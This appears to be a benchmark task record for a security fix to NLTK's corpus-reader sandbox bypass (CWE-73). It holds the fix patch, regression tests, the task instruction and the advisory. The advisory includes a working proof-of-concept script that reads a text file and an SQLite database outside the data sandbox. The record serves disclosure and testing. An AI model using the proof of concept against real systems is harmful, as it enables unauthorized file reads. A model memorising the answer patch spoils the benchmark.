@@ -1,0 +1,239 @@
+{
+  "id": "GHSA-3gq4-3j92-5w49",
+  "aliases": [
+    "CVE-2026-79674",
+    "PYSEC-2026-3736"
+  ],
+  "cwes": [
+    "CWE-73"
+  ],
+  "severity": "HIGH",
+  "package": "nltk",
+  "repo": {
+    "owner": "nltk",
+    "name": "nltk",
+    "url": "https://github.com/nltk/nltk"
+  },
+  "base_commit": "10d34b3f4fe3fec74b76527a409eb0acbac2e8ab",
+  "fix_commit": "bc007200d123c1a98d74c2eb230f5e06c53886b8",
+  "python_requires": ">=3.10",
+  "changed_source_files": [
+    "nltk/corpus/reader/api.py",
+    "nltk/corpus/reader/panlex_lite.py",
+    "nltk/corpus/reader/util.py"
+  ],
+  "changed_test_files": [
+    "nltk/test/unit/test_corpus_reader_pathsec.py",
+    "nltk/test/unit/test_verbnet.py"
+  ],
+  "source_patch": "diff --git a/nltk/corpus/reader/api.py b/nltk/corpus/reader/api.py\nindex 5d8fbf1..6cdd227 100644\n--- a/nltk/corpus/reader/api.py\n+++ b/nltk/corpus/reader/api.py\n@@ -15,6 +15,7 @@ import re\n from collections import defaultdict\n from itertools import chain\n \n+from nltk import pathsec\n from nltk.corpus.reader.util import *\n from nltk.data import FileSystemPathPointer, PathPointer, ZipFilePathPointer\n \n@@ -70,6 +71,18 @@ class CorpusReader:\n               for normalizing or converting the POS tags returned by the\n               ``tagged_...()`` methods.\n         \"\"\"\n+        # Defense in depth (CWE-73 / CWE-59; GHSA-3gq4-3j92-5w49, GHSA-p4rw):\n+        # validate the raw string root against the NLTK data sandbox before it\n+        # becomes a PathPointer, so a reader cannot be pointed outside the\n+        # sandbox by caller-supplied input and a reader that later reaches a raw\n+        # ``open()`` / ``sqlite3.connect()`` still cannot escape.  Under\n+        # ``pathsec.ENFORCE`` an out-of-sandbox root is refused; a corpus in a\n+        # custom location is authorized by registering it on ``nltk.data.path``.\n+        # The ``str`` test also covers ``FileSystemPathPointer`` (a ``str``\n+        # subclass), so a pointer root is validated too.\n+        if pathsec.ENFORCE and isinstance(root, str):\n+            pathsec.validate_path(root, context=\"CorpusReader.__init__\")\n+\n         # Convert the root to a path pointer, if necessary.\n         if isinstance(root, str) and not isinstance(root, PathPointer):\n             m = re.match(r\"(.*\\.zip)/?(.*)$|\", root)\ndiff --git a/nltk/corpus/reader/panlex_lite.py b/nltk/corpus/reader/panlex_lite.py\nindex fb30dfc..d1cb40f 100644\n--- a/nltk/corpus/reader/panlex_lite.py\n+++ b/nltk/corpus/reader/panlex_lite.py\n@@ -43,7 +43,16 @@ class PanLexLiteCorpusReader(CorpusReader):\n     \"\"\"\n \n     def __init__(self, root):\n-        self._c = sqlite3.connect(os.path.join(root, \"db.sqlite\")).cursor()\n+        from nltk.pathsec import validate_path\n+\n+        db_path = os.path.join(root, \"db.sqlite\")\n+        # PanLex Lite is an SQLite database under the corpus root.  A raw\n+        # sqlite3.connect() on a caller-supplied root reads outside the NLTK\n+        # data sandbox (CWE-73, GHSA-3gq4-3j92-5w49); routing the path through\n+        # pathsec first refuses an out-of-sandbox database, and required_root\n+        # also blocks a db.sqlite symlink that escapes the root (CWE-59).\n+        validate_path(db_path, context=\"PanLexLiteCorpusReader\", required_root=root)\n+        self._c = sqlite3.connect(db_path).cursor()\n \n         self._uid_lv = {}\n         self._lv_uid = {}\ndiff --git a/nltk/corpus/reader/util.py b/nltk/corpus/reader/util.py\nindex 858f6fe..119264e 100644\n--- a/nltk/corpus/reader/util.py\n+++ b/nltk/corpus/reader/util.py\n@@ -712,6 +712,17 @@ def _parse_sexpr_block(block):\n def find_corpus_fileids(root, regexp):\n     if not isinstance(root, PathPointer):\n         raise TypeError(\"find_corpus_fileids: expected a PathPointer\")\n+\n+    # Defense in depth (CWE-73, GHSA-3gq4-3j92-5w49): validate the root against\n+    # the NLTK data sandbox before scanning it.  A few readers call\n+    # find_corpus_fileids() before their super().__init__() runs the root check,\n+    # so without this an out-of-sandbox FileSystemPathPointer root would still be\n+    # enumerated (an os.walk directory listing) before construction is refused.\n+    from nltk import pathsec\n+\n+    if pathsec.ENFORCE:\n+        pathsec.validate_path(root, context=\"find_corpus_fileids\")\n+\n     regexp += \"$\"\n \n     # Find fileids in a zipfile: scan the zipfile's namelist.  Filter\n",
+  "test_patch": "diff --git a/nltk/test/unit/test_corpus_reader_pathsec.py b/nltk/test/unit/test_corpus_reader_pathsec.py\nindex f1dfe78..3d483da 100644\n--- a/nltk/test/unit/test_corpus_reader_pathsec.py\n+++ b/nltk/test/unit/test_corpus_reader_pathsec.py\n@@ -137,3 +137,281 @@ def test_pathsec_open_write_modes_still_contained(corpus_root):\n                 corpus_root[\"link\"], mode, required_root=corpus_root[\"root\"]\n             ):\n                 pass\n+\n+\n+# ---------------------------------------------------------------------------\n+# CorpusReader.__init__ reader-root validation (CWE-73, GHSA-3gq4-3j92-5w49)\n+# ---------------------------------------------------------------------------\n+\n+\n+@pytest.fixture\n+def controlled_sandbox(monkeypatch):\n+    \"\"\"Exactly one allowed root, plus an out-of-sandbox dir and an in-root\n+    symlink that escapes it -- so containment is tested independent of the\n+    ambient tempdir that ``_get_allowed_roots`` would otherwise allow.\"\"\"\n+    from pathlib import Path\n+\n+    from nltk import pathsec\n+\n+    allowed = os.path.realpath(tempfile.mkdtemp(prefix=\"allowed_\"))\n+    outside = os.path.realpath(tempfile.mkdtemp(prefix=\"outside_\"))\n+    os.makedirs(os.path.join(allowed, \"corpus\"), exist_ok=True)\n+    escape = os.path.join(allowed, \"escape\")\n+    os.symlink(outside, escape)  # in-root symlink -> outside\n+    monkeypatch.setattr(pathsec, \"ENFORCE\", True)\n+    monkeypatch.setattr(pathsec, \"_get_allowed_roots\", lambda: {Path(allowed)})\n+    return {\"allowed\": allowed, \"outside\": outside, \"escape\": escape}\n+\n+\n+def test_reader_root_in_sandbox_constructs(controlled_sandbox):\n+    \"\"\"A root inside the sandbox constructs normally.\"\"\"\n+    from nltk.corpus.reader.api import CorpusReader\n+\n+    CorpusReader(os.path.join(controlled_sandbox[\"allowed\"], \"corpus\"), [])\n+\n+\n+def test_reader_root_outside_sandbox_is_refused(controlled_sandbox):\n+    \"\"\"A string root outside the sandbox is refused at construction (CWE-73).\"\"\"\n+    from nltk.corpus.reader.api import CorpusReader\n+\n+    with pytest.raises((PermissionError, ValueError)):\n+        CorpusReader(controlled_sandbox[\"outside\"], [])\n+\n+\n+def test_reader_root_symlink_escape_is_refused(controlled_sandbox):\n+    \"\"\"An in-sandbox symlink whose target resolves outside the sandbox is\n+    refused -- the check resolves symlinks (CWE-59).\"\"\"\n+    from nltk.corpus.reader.api import CorpusReader\n+\n+    with pytest.raises((PermissionError, ValueError)):\n+        CorpusReader(controlled_sandbox[\"escape\"], [])\n+\n+\n+def test_reader_root_pathpointer_outside_is_refused(controlled_sandbox):\n+    \"\"\"FileSystemPathPointer is a str subclass, so a pointer root pointing\n+    outside the sandbox is validated and refused too.\"\"\"\n+    from nltk.corpus.reader.api import CorpusReader\n+    from nltk.data import FileSystemPathPointer\n+\n+    with pytest.raises((PermissionError, ValueError)):\n+        CorpusReader(FileSystemPathPointer(controlled_sandbox[\"outside\"]), [])\n+\n+\n+def test_reader_root_check_skipped_when_enforcement_off(\n+    controlled_sandbox, monkeypatch\n+):\n+    \"\"\"When the sandbox is disabled entirely, construction is not blocked.\"\"\"\n+    from nltk import pathsec\n+    from nltk.corpus.reader.api import CorpusReader\n+\n+    monkeypatch.setattr(pathsec, \"ENFORCE\", False)\n+    CorpusReader(controlled_sandbox[\"outside\"], [])\n+\n+\n+def test_panlex_lite_outside_sandbox_db_refused(controlled_sandbox):\n+    \"\"\"GHSA-3gq4: PanLexLiteCorpusReader must not sqlite3.connect() an\n+    out-of-sandbox database; the path is validated through pathsec first.\"\"\"\n+    import sqlite3\n+\n+    from nltk.corpus.reader.panlex_lite import PanLexLiteCorpusReader\n+\n+    db = sqlite3.connect(os.path.join(controlled_sandbox[\"outside\"], \"db.sqlite\"))\n+    db.execute(\"create table lv(uid text, lv text, lc text, tt text)\")\n+    db.commit()\n+    db.close()\n+    with pytest.raises((PermissionError, ValueError)):\n+        PanLexLiteCorpusReader(controlled_sandbox[\"outside\"])\n+\n+\n+def test_panlex_lite_in_sandbox_db_loads(controlled_sandbox):\n+    \"\"\"A PanLex Lite database inside the sandbox still loads normally.\"\"\"\n+    import sqlite3\n+\n+    from nltk.corpus.reader.panlex_lite import PanLexLiteCorpusReader\n+\n+    root = os.path.join(controlled_sandbox[\"allowed\"], \"panlex\")\n+    os.makedirs(root)\n+    db = sqlite3.connect(os.path.join(root, \"db.sqlite\"))\n+    db.execute(\"create table lv(uid text, lv text, lc text, tt text)\")\n+    db.execute(\"insert into lv values ('u1','lv1','en','English')\")\n+    db.commit()\n+    db.close()\n+    reader = PanLexLiteCorpusReader(root)\n+    assert reader.language_varieties() == [(\"u1\", \"English\")]\n+\n+\n+def test_lin_thesaurus_outside_sandbox_refused(controlled_sandbox):\n+    \"\"\"GHSA-3gq4 second vector: LinThesaurusCorpusReader eagerly reads its data\n+    files at construction; an out-of-sandbox root must be refused.\"\"\"\n+    from nltk.corpus.reader.lin import LinThesaurusCorpusReader\n+\n+    with open(os.path.join(controlled_sandbox[\"outside\"], \"sim.lsp\"), \"w\") as fh:\n+        fh.write('(\"x\" (desc 1.0)\\n\\t\"y\"\\t0.9\\n))\\n')\n+    with pytest.raises((PermissionError, ValueError)):\n+        LinThesaurusCorpusReader(controlled_sandbox[\"outside\"])\n+\n+\n+def test_find_corpus_fileids_refuses_out_of_sandbox_walk(controlled_sandbox):\n+    \"\"\"find_corpus_fileids() validates the root before os.walk, so a reader that\n+    calls it before super().__init__() cannot even enumerate an out-of-sandbox\n+    directory (CWE-73 defense in depth).\"\"\"\n+    from nltk.corpus.reader.util import find_corpus_fileids\n+    from nltk.data import FileSystemPathPointer\n+\n+    root = FileSystemPathPointer(controlled_sandbox[\"outside\"])\n+    with pytest.raises((PermissionError, ValueError)):\n+        find_corpus_fileids(root, r\".*\")\n+\n+\n+# ---------------------------------------------------------------------------\n+# Exhaustive sweep: NO corpus reader may reach a raw file/DB/network/enumeration\n+# sink on an out-of-sandbox root (CWE-73, GHSA-3gq4-3j92-5w49). This drives every\n+# CorpusReader subclass with a caller-supplied out-of-sandbox root (both a plain\n+# string and a FileSystemPathPointer) and fails if any raw sink touches a path\n+# under the attacker root.\n+# ---------------------------------------------------------------------------\n+\n+\n+def test_no_corpus_reader_leaks_out_of_sandbox(monkeypatch, tmp_path):\n+    import builtins\n+    import codecs\n+    import gzip\n+    import importlib\n+    import inspect\n+    import io\n+    import pkgutil\n+    import sqlite3\n+    from pathlib import Path\n+\n+    import nltk.corpus.reader as reader_pkg\n+    from nltk.corpus.reader.api import CorpusReader\n+    from nltk.data import FileSystemPathPointer\n+\n+    out = os.path.realpath(tempfile.mkdtemp(dir=tmp_path))  # attacker-controlled\n+    sandbox = os.path.realpath(tempfile.mkdtemp(dir=tmp_path))  # the only allowed root\n+\n+    # Populate the attacker root with fixtures using the REAL open, BEFORE any\n+    # instrumentation, so reader globs (r\".*\") have something to match.\n+    for nm in (\n+        \"a.txt\",\n+        \"cat.txt\",\n+        \"README\",\n+        \"LICENSE\",\n+        \"citation.bib\",\n+        \"f.xml\",\n+        \"1.xml\",\n+        \"sim.lsp\",\n+        \"simN.lsp\",\n+        \"a.pos\",\n+        \"a.conll\",\n+        \"a.tag\",\n+        \"a.cha\",\n+        \"cats.txt\",\n+    ):\n+        with open(os.path.join(out, nm), \"w\") as fh:\n+            fh.write(\"x\\n\")\n+    db = sqlite3.connect(os.path.join(out, \"db.sqlite\"))\n+    db.execute(\"create table lv(uid text, lv text, lc text, tt text)\")\n+    db.execute(\"create table dnx(ex int, mn int, uq int, ap int, ui text)\")\n+    db.execute(\"create table ex(ex int, tt text, lv text, uq int)\")\n+    db.commit()\n+    db.close()\n+\n+    monkeypatch.setattr(pathsec, \"ENFORCE\", True)\n+    monkeypatch.setattr(pathsec, \"_get_allowed_roots\", lambda: {Path(sandbox)})\n+    monkeypatch.setattr(pathsec.os, \"getcwd\", lambda: \"/nonexistent-cwd-guard\")\n+\n+    leaks = []\n+\n+    def _under_attacker_root(p):\n+        try:\n+            return os.path.realpath(str(p)).startswith(out)\n+        except Exception:\n+            return False\n+\n+    def _instrument(module, attr, label, patharg=0):\n+        original = getattr(module, attr)\n+\n+        def wrapper(*args, **kwargs):\n+            if args and _under_attacker_root(args[patharg]):\n+                leaks.append((label, str(args[patharg])))\n+            return original(*args, **kwargs)\n+\n+        monkeypatch.setattr(module, attr, wrapper)\n+\n+    # content sinks\n+    _instrument(builtins, \"open\", \"open\")\n+    _instrument(codecs, \"open\", \"codecs.open\")\n+    _instrument(io, \"open\", \"io.open\")\n+    _instrument(gzip, \"open\", \"gzip.open\")\n+    _instrument(sqlite3, \"connect\", \"sqlite3.connect\")\n+    _instrument(os, \"open\", \"os.open\")\n+    # directory-enumeration sinks (information disclosure)\n+    _instrument(os, \"walk\", \"os.walk\")\n+    _instrument(os, \"listdir\", \"os.listdir\")\n+    _instrument(os, \"scandir\", \"os.scandir\")\n+\n+    # enumerate every concrete CorpusReader subclass\n+    classes = {}\n+    for _, modname, _ in pkgutil.iter_modules(reader_pkg.__path__):\n+        try:\n+            mod = importlib.import_module(\"nltk.corpus.reader.\" + modname)\n+        except Exception:\n+            continue\n+        for name, obj in inspect.getmembers(mod, inspect.isclass):\n+            if (\n+                issubclass(obj, CorpusReader)\n+                and obj is not CorpusReader\n+                and obj.__module__ == mod.__name__\n+            ):\n+                classes[f\"{modname}.{name}\"] = obj\n+\n+    outp = FileSystemPathPointer(out)\n+    triggers = (\n+        \"fileids\",\n+        \"words\",\n+        \"sents\",\n+        \"paras\",\n+        \"raw\",\n+        \"tagged_words\",\n+        \"parsed_sents\",\n+        \"language_varieties\",\n+        \"entries\",\n+        \"xml\",\n+    )\n+    exercised = 0\n+    for cls in classes.values():\n+        reader = None\n+        for args in ((out, r\".*\"), (outp, r\".*\"), (out,), (outp,)):\n+            try:\n+                reader = cls(*args)\n+                break\n+            except (PermissionError, ValueError):\n+                reader = None  # blocked at construction -> good\n+                break\n+            except TypeError:\n+                continue  # signature mismatch -> try next\n+            except Exception:\n+                reader = None\n+                break\n+        if reader is not None:\n+            exercised += 1\n+            for meth in triggers:\n+                fn = getattr(reader, meth, None)\n+                if callable(fn):\n+                    try:\n+                        res = fn()\n+                        if hasattr(res, \"__iter__\") and not isinstance(\n+                            res, (str, bytes)\n+                        ):\n+                            list(res)\n+                    except Exception:\n+                        pass\n+\n+    assert not leaks, (\n+        \"corpus reader(s) reached a raw sink on the out-of-sandbox attacker root \"\n+        f\"(CWE-73 leak): {leaks[:10]}\"\n+    )\n+    # sanity: the sweep must actually have discovered and driven the readers,\n+    # otherwise a silent import/enumeration failure would make it pass vacuously.\n+    assert len(classes) > 40, f\"only {len(classes)} readers discovered\"\ndiff --git a/nltk/test/unit/test_verbnet.py b/nltk/test/unit/test_verbnet.py\nindex 8ca4bc9..c26ad3e 100644\n--- a/nltk/test/unit/test_verbnet.py\n+++ b/nltk/test/unit/test_verbnet.py\n@@ -40,6 +40,14 @@ def _corpus_available(path):\n     )\n \n \n+# Corpora loaded from a custom location (outside nltk_data) must be registered on\n+# nltk.data.path to be readable under the pathsec sandbox (ENFORCE); this is the\n+# supported way to authorize a custom corpus root.  Register the ones present.\n+for _custom_root in (_VN32_ROOT, _VN33_ROOT):\n+    if _corpus_available(_custom_root) and _custom_root not in nltk.data.path:\n+        nltk.data.path.append(_custom_root)\n+\n+\n # ---------------------------------------------------------\n # Regex unit tests (no corpus required)\n # ---------------------------------------------------------\n",
+  "summary": "NLTK: Corpus Reader Sandbox Bypass",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `nltk` has a security vulnerability (CWE-73). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "unit.test_corpus_reader_pathsec::test_find_corpus_fileids_refuses_out_of_sandbox_walk",
+    "unit.test_corpus_reader_pathsec::test_lin_thesaurus_outside_sandbox_refused",
+    "unit.test_corpus_reader_pathsec::test_no_corpus_reader_leaks_out_of_sandbox",
+    "unit.test_corpus_reader_pathsec::test_panlex_lite_outside_sandbox_db_refused",
+    "unit.test_corpus_reader_pathsec::test_reader_root_outside_sandbox_is_refused",
+    "unit.test_corpus_reader_pathsec::test_reader_root_pathpointer_outside_is_refused",
+    "unit.test_corpus_reader_pathsec::test_reader_root_symlink_escape_is_refused"
+  ],
+  "p2p_tests": [
+    "unit.test_corpus_reader_pathsec::test_mte_file_reader_rejects_out_of_root",
+    "unit.test_corpus_reader_pathsec::test_panlex_lite_in_sandbox_db_loads",
+    "unit.test_corpus_reader_pathsec::test_pathsec_open_blocks_hardlink_escape",
+    "unit.test_corpus_reader_pathsec::test_pathsec_open_final_symlink_atomic_reject",
+    "unit.test_corpus_reader_pathsec::test_pathsec_open_no_unsafe_fallback_on_oserror",
+    "unit.test_corpus_reader_pathsec::test_pathsec_open_reads_legit_in_root_file",
+    "unit.test_corpus_reader_pathsec::test_pathsec_open_write_modes_still_contained",
+    "unit.test_corpus_reader_pathsec::test_reader_root_check_skipped_when_enforcement_off",
+    "unit.test_corpus_reader_pathsec::test_reader_root_in_sandbox_constructs",
+    "unit.test_corpus_reader_pathsec::test_required_root_blocks_symlink_escape",
+    "unit.test_corpus_reader_pathsec::test_xmlcorpusview_string_fileid_does_not_crash_without_root",
+    "unit.test_verbnet.TestRealEntries::test_v21_accompany_51_7",
+    "unit.test_verbnet.TestRealEntries::test_v21_admire_31_2_1",
+    "unit.test_verbnet.TestRealEntries::test_v21_animal_sounds_38",
+    "unit.test_verbnet.TestRealEntries::test_v21_put_9_1_2",
+    "unit.test_verbnet.TestRealEntries::test_v21_weather_57",
+    "unit.test_verbnet.TestRealEntries::test_v32_absorb_39_8",
+    "unit.test_verbnet.TestRealEntries::test_v32_advise_37_9_1",
+    "unit.test_verbnet.TestRealEntries::test_v32_amalgamate_22_2_3_1_1",
+    "unit.test_verbnet.TestRealEntries::test_v32_body_internal_motion_49",
+    "unit.test_verbnet.TestRealEntries::test_v32_entity_specific_cos_45_5",
+    "unit.test_verbnet.TestRealEntries::test_v33_accept_77_1",
+    "unit.test_verbnet.TestRealEntries::test_v33_acquiesce_95_1_1",
+    "unit.test_verbnet.TestRealEntries::test_v33_act_114",
+    "unit.test_verbnet.TestRealEntries::test_v33_act_114_1",
+    "unit.test_verbnet.TestRealEntries::test_v33_act_114_1_1",
+    "unit.test_verbnet.TestRealEntries::test_v33_entity_specific_modes_being_47_2",
+    "unit.test_verbnet.TestRegexPatterns::test_longid_rejects_numeric_prefix",
+    "unit.test_verbnet.TestRegexPatterns::test_longid_rejects_pure_digits",
+    "unit.test_verbnet.TestRegexPatterns::test_longid_simple",
+    "unit.test_verbnet.TestRegexPatterns::test_longid_underscore",
+    "unit.test_verbnet.TestRegexPatterns::test_longid_with_dash_shortid",
+    "unit.test_verbnet.TestRegexPatterns::test_shortid_complex",
+    "unit.test_verbnet.TestRegexPatterns::test_shortid_dashed",
+    "unit.test_verbnet.TestRegexPatterns::test_shortid_dotted",
+    "unit.test_verbnet.TestRegexPatterns::test_shortid_rejects_alpha",
+    "unit.test_verbnet.TestVersionParameter::test_invalid_version_raises",
+    "unit.test_verbnet.TestVersionParameter::test_supported_versions"
+  ],
+  "test_files": [
+    "nltk/test/unit/test_corpus_reader_pathsec.py",
+    "nltk/test/unit/test_verbnet.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 38,
+  "n_after_pass": 45,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "astroid==4.3.4",
+    "backports.asyncio.runner==1.2.0",
+    "cachetools==7.3.1",
+    "certifi==2026.10.23",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cloudpickle==3.1.2",
+    "colorama==0.4.6",
+    "coverage==7.16.2",
+    "defusedxml==0.7.1",
+    "dill==0.4.1",
+    "distlib==0.4.4",
+    "exceptiongroup==1.3.1",
+    "filelock==4.1.0",
+    "freezegun==1.5.5",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "isort==9.0.2",
+    "joblib==1.6.0",
+    "mccabe==0.7.0",
+    "mock==5.2.0",
+    "mypy_extensions==1.2.0",
+    "nose==1.3.7",
+    "packaging==26.3",
+    "pip==23.0.1",
+    "platformdirs==4.12.4",
+    "pluggy==1.7.0",
+    "Pygments==2.21.0",
+    "pylint==4.1.3",
+    "pyproject-api==1.11.4",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-cov==7.1.0",
+    "pytest-mock==3.17.0",
+    "python-dateutil==3.0.0",
+    "python-discovery==1.9.5",
+    "PyYAML==6.0.3",
+    "regex==2026.9.29",
+    "requests==2.34.2",
+    "requests-mock==1.12.1",
+    "responses==0.26.3",
+    "setuptools==79.0.1",
+    "six==1.17.0",
+    "tomli==2.5.0",
+    "tomli_w==1.2.0",
+    "tomlkit==0.15.2",
+    "tox==4.65.0",
+    "tqdm==4.70.1",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==2.8.0",
+    "virtualenv==21.15.6",
+    "wheel==0.46.3"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-3gq4-3j92-5w49",
+      "summary": "NLTK: Corpus Reader Sandbox Bypass",
+      "details": "## Summary\n\nNLTK corpus-reader constructors can still reach outside-root file and database reads before the `nltk.pathsec` sandbox boundary is enforced.\n\nThe PoC shows the safe path blocked by `pathsec.open`, then `LinThesaurusCorpusReader` and `PanLexLiteCorpusReader` succeeding in the same process.\n\n## Affected Product\n\n- Product: NLTK\n- Asset / component: `nltk.corpus.reader` constructors\n- Version tested: `3.10.2`\n- Deployment / package / tag: commit `474af1f5a94b1b8d53fc2b6defec3a2ce7633b74` / PyPI `nltk`\n- Environment used for verification: Python 3.13.14\n\n## Vulnerability Details\n\n- Vulnerability class: path sandbox bypass / external control of file path\n- Required privileges: none beyond the ability to supply a corpus root path to a consumer call site\n- Entry point: `LinThesaurusCorpusReader(root)` and `PanLexLiteCorpusReader(root)`\n- Trust boundary crossed: NLTK data-root sandbox enforced by `nltk.pathsec`\n- Root affected functions:\n  - [CorpusReader.__init__](https://github.com/nltk/nltk/blob/474af1f5a94b1b8d53fc2b6defec3a2ce7633b74/nltk/corpus/reader/api.py#L73-L80)\n  - [LinThesaurusCorpusReader.__init__](https://github.com/nltk/nltk/blob/474af1f5a94b1b8d53fc2b6defec3a2ce7633b74/nltk/corpus/reader/lin.py#L37-L43)\n  - [PanLexLiteCorpusReader.__init__](https://github.com/nltk/nltk/blob/474af1f5a94b1b8d53fc2b6defec3a2ce7633b74/nltk/corpus/reader/panlex_lite.py#L45-L46)\n- Measured unsafe effect: outside-root file/database reads still happen with `ENFORCE=True`\n\n## Root Cause\n\n`CorpusReader.__init__()` turns a string root into a `FileSystemPathPointer` without any `pathsec` validation, and these readers then use builtin `open()` or `sqlite3.connect()` directly on derived paths. The constructor path therefore never hits the sandbox guard that `pathsec.open()` enforces.\n\n```python\nif zipfile:\n    root = ZipFilePathPointer(zipfile, zipentry)\nelse:\n    root = FileSystemPathPointer(root)\n\nwith open(path) as lin_file:\n    ...\n\nself._c = sqlite3.connect(os.path.join(root, \"db.sqlite\")).cursor()\n```\n\n## Proof of Concept\n\nSave the script as `hy01_raw_path_poc.py` in the checkout root and run `python hy01_raw_path_poc.py`.\n\n```python\n#!/usr/bin/env python3\n\"\"\"PoC for HY-01: corpus-reader sandbox bypass.\n\nThis script proves three facts:\n- pathsec blocks a direct read through the sandboxed file API\n- LinThesaurusCorpusReader still reaches builtin open() on an outside path\n- PanLexLiteCorpusReader still opens an outside sqlite database and loads data\n\"\"\"\n\nfrom __future__ import annotations\n\nimport builtins\nimport pathlib\nimport sqlite3\nimport sys\nimport tempfile\nfrom unittest.mock import patch\n\ntry:\n    import nltk.pathsec as pathsec\n    from nltk.corpus.reader.lin import LinThesaurusCorpusReader\n    from nltk.corpus.reader.panlex_lite import PanLexLiteCorpusReader\nexcept ModuleNotFoundError:\n    here = pathlib.Path(__file__).resolve()\n    for base in (here.parent, *here.parents):\n        if (base / \"nltk\").is_dir() and (base / \"setup.py\").exists():\n            sys.path.insert(0, str(base))\n            break\n    else:\n        raise RuntimeError(\n            \"Could not import nltk. Run this script from an NLTK checkout root \"\n            \"or from an environment where the current checkout is installed.\"\n        )\n\n    import nltk.pathsec as pathsec\n    from nltk.corpus.reader.lin import LinThesaurusCorpusReader\n    from nltk.corpus.reader.panlex_lite import PanLexLiteCorpusReader\n\n\ndef main() -> int:\n    pathsec.ENFORCE = True\n\n    with patch.object(pathsec, \"_get_allowed_roots\", lambda: set()):\n        with patch.object(pathsec.os, \"getcwd\", lambda: \"sandbox-disabled\"):\n            with tempfile.TemporaryDirectory() as tmp:\n                tmpdir = pathlib.Path(tmp)\n                outside = tmpdir / \"outside\"\n                outside.mkdir()\n\n                blocked_file = outside / \"blocked.txt\"\n                blocked_file.write_text(\"blocked\", encoding=\"utf-8\")\n\n                control_target = str(blocked_file)\n                try:\n                    with pathsec.open(control_target, \"rb\"):\n                        raise AssertionError(\n                            \"pathsec.open unexpectedly allowed control path\"\n                        )\n                except PermissionError:\n                    print(\"control:pathsec.open=blocked\")\n\n                lin_root = tmpdir / \"lin\"\n                lin_root.mkdir()\n                lin_file = lin_root / \"simN.lsp\"\n                lin_file.write_text(\n                    '(\"business\" (desc 1.0)\\n\\t\"enterprise\"\\t0.9\\n))\\n',\n                    encoding=\"utf-8\",\n                )\n\n                opened = []\n                real_open = builtins.open\n\n                def tracking_open(*args, **kwargs):\n                    opened.append(str(args[0]))\n                    return real_open(*args, **kwargs)\n\n                with patch(\"builtins.open\", tracking_open):\n                    LinThesaurusCorpusReader(str(lin_root))\n\n                if any(p.endswith(\"simN.lsp\") for p in opened):\n                    print(\"lin:outside_root_open=success\")\n                else:\n                    raise AssertionError(\"LinThesaurusCorpusReader did not open data\")\n\n                panlex_root = tmpdir / \"panlex\"\n                panlex_root.mkdir()\n                db_path = panlex_root / \"db.sqlite\"\n                db = sqlite3.connect(db_path)\n                cur = db.cursor()\n                cur.execute(\"create table lv(uid text, lv text, lc text, tt text)\")\n                cur.execute(\"create table dnx(ex int, mn int, uq int, ap int, ui text)\")\n                cur.execute(\"create table ex(ex int, tt text, lv text, uq int)\")\n                cur.execute(\n                    \"insert into lv(uid, lv, lc, tt) values ('u1', 'lv1', 'en', 'English')\"\n                )\n                db.commit()\n                db.close()\n\n                reader = PanLexLiteCorpusReader(str(panlex_root))\n                result = reader.language_varieties()\n                if result == [(\"u1\", \"English\")]:\n                    print(\"panlex:language_varieties=success\")\n                else:\n                    raise AssertionError(\"PanLexLiteCorpusReader did not load data\")\n\n    return 0\n\n\nif __name__ == \"__main__\":\n    raise SystemExit(main())\n```\n\nExpected output:\n\n```\ncontrol:pathsec.open=blocked\nlin:outside_root_open=success\npanlex:language_varieties=success\n```\n## Impact\n\nA caller can make NLTK read filesystem content outside the intended NLTK data sandbox through public corpus-reader constructors. In the PoC, that includes a local text file and a local SQLite db.\n\n## Severity\n\n- Base Score: 7.5 (High)\n- Severity reasoning:\n  The bug is reliably triggerable by caller-controlled path input and exposes data outside the intended trust boundary; no special privileges are needed inside the process.\n\n## Remediation\n\nValidate raw string roots before constructing readers, and route all corpus-root/path handling through `pathsec` or a validated `PathPointer`. Remove direct builtin `open()` and direct `sqlite3.connect(os.path.join(...))` use on constructor-derived paths.",
+      "aliases": [
+        "CVE-2026-79674",
+        "PYSEC-2026-3736"
+      ],
+      "published": "2026-09-08T16:57:08Z",
+      "modified": "2026-09-08T17:15:03.431037417Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-73"
+      ],
+      "affected": [
+        {
+          "package": "nltk",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "3.10.3"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/security/advisories/GHSA-3gq4-3j92-5w49"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-79674"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/commit/bc007200d123c1a98d74c2eb230f5e06c53886b8"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/nltk/nltk"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/nltk/nltk/releases/tag/v3.10.3"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/pypa/advisory-database/tree/main/vulns/nltk/PYSEC-2026-3736.yaml"
+        },
+        {
+          "type": "WEB",
+          "url": "https://www.vulncheck.com/advisories/nltk-path-traversal-via-corpus-reader-constructors"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-3gq4-3j92-5w49",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-3736",
+          "summary": "",
+          "details": "NLTK versions before 3.10.3 contain a path sandbox bypass vulnerability in corpus-reader constructors that allows attackers to read files outside the intended data root. Attackers can supply arbitrary corpus root paths to LinThesaurusCorpusReader and PanLexLiteCorpusReader constructors to access filesystem content and SQLite databases outside the pathsec sandbox boundary.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-3736"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
